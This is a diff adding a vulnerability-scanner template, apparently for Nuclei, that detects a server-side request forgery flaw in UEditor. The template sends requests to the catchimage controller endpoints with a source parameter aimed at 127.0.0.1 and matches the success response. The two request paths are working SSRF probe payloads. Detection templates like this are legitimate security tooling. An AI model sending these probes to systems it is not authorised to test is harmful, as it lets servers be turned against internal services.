@@ -1,0 +1,25 @@
+id: ueditor-ssrf
+info:
+  name: UEditor - Server Side Request Forgery
+  severity: medium
+  tags:
+  - ueditor
+  - ssrf
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/ueditor/php/controller.php?action=catchimage&source[]=http://127.0.0.1:{{rand_text_numeric(6)}}/?1.png'
+  - '{{BaseURL}}/ueditor/jsp/controller.jsp?action=catchimage&source[]=http://127.0.0.1:{{rand_text_numeric(6)}}/?1.png'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - \u94fe\u63a5\u4e0d\u53ef\u7528
+    - '"original":'
+    - '"SUCCESS"'
+  - type: status
+    status:
+    - 200
